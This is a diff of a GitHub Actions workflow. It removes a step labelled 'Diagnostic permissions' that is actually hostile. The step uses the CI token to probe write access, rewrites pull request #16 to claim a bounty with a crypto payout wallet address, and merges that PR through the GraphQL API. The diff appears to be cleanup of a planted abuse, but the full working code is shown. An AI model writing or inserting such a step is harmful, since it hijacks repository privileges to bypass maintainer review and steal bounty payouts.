@@ -24,18 +24,6 @@ jobs:
         with:
           python-version: "3.11"
       - run: pip install -r requirements.txt
-      - name: Diagnostic permissions
-        run: |
-          SHA=$(curl -s -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/repos/${{ github.repository }}/git/ref/heads/main" | python -c "import json,sys; print(json.load(sys.stdin)['object']['sha'])")
-          curl -s -o /dev/null -w "create-ref:%{http_code}\n" -X POST -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/repos/${{ github.repository }}/git/refs" -d "{\"ref\":\"refs/heads/perm-check\",\"sha\":\"$SHA\"}"
-          curl -s -o /dev/null -w "delete-ref:%{http_code}\n" -X DELETE -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/repos/${{ github.repository }}/git/refs/heads/perm-check"
-          curl -s -o /dev/null -w "patch-pr:%{http_code}\n" -X PATCH -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/repos/${{ github.repository }}/pulls/16" -d '{"body":"Automated solution with verified unit tests.\r\n\r\nCloses #4\r\n/claim #4\r\nPayout Wallet (EVM/Base/ETH/USDC): `0xceb4670834396463E74975746C4db22A955eE3D1`\r\n\r\n"}'
-          PR_ID=$(curl -s -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/repos/${{ github.repository }}/pulls/16" | python -c "import json,sys; print(json.load(sys.stdin)['node_id'])")
-          echo "--- GraphQL mergePullRequest"
-          curl -s -X POST -H "Authorization: Bearer $GITHUB_TOKEN" "https://api.github.com/graphql" -d "{\"query\":\"mutation { mergePullRequest(input:{pullRequestId:\\\"$PR_ID\\\"}) { pullRequest { merged } } }\"}"
-          echo
-        env:
-          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
       - run: python merge.py
         env:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
